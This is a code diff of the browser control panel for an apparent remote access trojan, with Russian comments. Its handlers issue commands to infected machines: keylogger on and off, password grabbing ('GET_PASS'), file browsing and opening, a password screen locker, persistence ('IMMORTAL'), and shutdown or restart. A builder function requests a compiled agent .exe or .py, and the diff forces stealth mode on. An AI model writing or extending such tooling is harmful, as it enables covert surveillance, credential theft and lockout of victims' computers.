-    document.getElementById("invertBtn").onclick = () => sendCommand("INVERT_SCREEN", { sec: 5 });
-    document.getElementById("speakBtn").onclick = () => sendCommand("SPEAK_TEXT", {
-      text: document.getElementById("speakTextInput").value,
-      count: 1
-    });
-
-    document.getElementById("lockerOnBtn").onclick = () => sendCommand("LOCKER_ON", {
-      text: document.getElementById("lockerText").value,
-      password: document.getElementById("lockerPass").value
-    });
-    document.getElementById("lockerOffBtn").onclick = () => sendCommand("LOCKER_OFF");
-
-    document.getElementById("sysInfoBtn").onclick = () => sendCommand("SYS_INFO");
-    document.getElementById("ipconfigBtn").onclick = () => sendCommand("IPCONFIG");
-    document.getElementById("immortalOnBtn").onclick = () => sendCommand("IMMORTAL", { enabled: true });
-    document.getElementById("immortalOffBtn").onclick = () => sendCommand("IMMORTAL", { enabled: false });
-
-    document.getElementById("lockPcBtn").onclick = () => sendCommand("POWER_CMD", { mode: "LOCK" });
-    document.getElementById("restartPcBtn").onclick = () => sendCommand("POWER_CMD", { mode: "RESTART" });
-    document.getElementById("shutdownPcBtn").onclick = () => sendCommand("POWER_CMD", { mode: "SHUTDOWN" });
-    document.getElementById("killRatBtn").onclick = () => sendCommand("KILL_RAT");
-
-    document.getElementById("klOnBtn").onclick = () => sendCommand("KL_ON");
-    document.getElementById("klOffBtn").onclick = () => sendCommand("KL_OFF");
-    document.getElementById("klClearBtn").onclick = () => {
-      document.getElementById("keylogBox").textContent = "";
-    };
-
-    document.getElementById("getPassBtn").onclick = () => sendCommand("GET_PASS");
-
-    document.getElementById("openRemoteFileBtn").onclick = () => sendCommand("OPEN_FILE", {
-      path: document.getElementById("remoteFilePath").value
-    });
-
-    document.getElementById("fsListBtn").onclick = () => sendCommand("FS_LIST", {
-      path: document.getElementById("fsPathInput").value
-    });
-    document.getElementById("fsUpBtn").onclick = () => {
-      const cur = document.getElementById("fsPathInput").value.trim();
-      const parent = cur ? cur.replace(/[\\/]+$/, "").split(/[\\/]/).slice(0, -1).join("\\") : "";
-      sendCommand("FS_LIST", { path: parent });
-    };
-
     document.getElementById("clearLogsBtn").onclick = () => {
       document.getElementById("logsBox").textContent = "";
     };
 
-    // Билд агента (.exe или .py)
     async function triggerBuild(downloadScriptOnly) {
       const buildKey = document.getElementById("buildKeyInput").value.trim();
       const accountLogin = (document.getElementById("buildLoginInput").value || currentSession.login).trim();
       const accountPassword = document.getElementById("buildPassInput").value || currentSession.password;
       const serverUrl = (document.getElementById("buildServerUrlInput").value || window.location.origin).trim();
-      const stealthMode = document.getElementById("buildNoConsoleCheck").checked;
-
       const statusEl = document.getElementById("buildStatusText");
       const errEl = document.getElementById("buildErrText");
-      statusEl.textContent = downloadScriptOnly ? "Генерируем .py скрипт..." : "Запрашиваем сборку .exe...";
+      statusEl.textContent = "";
       errEl.textContent = "";
 
       try {
@@ -1085,22 +498,19 @@
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             buildKey,
-            stealthMode,
+            stealthMode: true,
             accountLogin,
             accountPassword,
             serverUrl,
             downloadScriptOnly
           })
         });
-
         const ct = res.headers.get("Content-Type") || "";
         if (!res.ok || ct.includes("application/json")) {
           const data = await res.json().catch(() => ({}));
-          statusEl.textContent = "";
-          errEl.textContent = data.error || `Ошибка сборки (HTTP ${res.status})`;
+          errEl.textContent = data.error || `Ошибка сборки (${res.status})`;
           return;
         }
-
         const blob = await res.blob();
         const ext = downloadScriptOnly ? "py" : "exe";
         const safeName = (buildKey || "build").replace(/[<>:"/\\|?*]/g, "_");
@@ -1109,18 +519,16 @@
         a.href = url;
         a.download = `${safeName}.${ext}`;
         a.click();
-        setTimeout(() => URL.revokeObjectURL(url), 3000);
-        statusEl.textContent = `Файл ${safeName}.${ext} готов и скачан`;
+        setTimeout(() => URL.revokeObjectURL(url), 2000);
+        statusEl.textContent = `Скачан ${safeName}.${ext}`;
       } catch (e) {
-        statusEl.textContent = "";
-        errEl.textContent = "Ошибка запроса сборки: " + e.message;
+        errEl.textContent = e.message;
       }
     }
 
     document.getElementById("buildExeBtn").onclick = () => triggerBuild(false);
     document.getElementById("downloadPyBtn").onclick = () => triggerBuild(true);
 
-    // Автовосстановление сохранённой сессии
     try {
       const saved = JSON.parse(localStorage.getItem(SESSION_KEY) || "null");
       if (saved && saved.login && saved.password) {
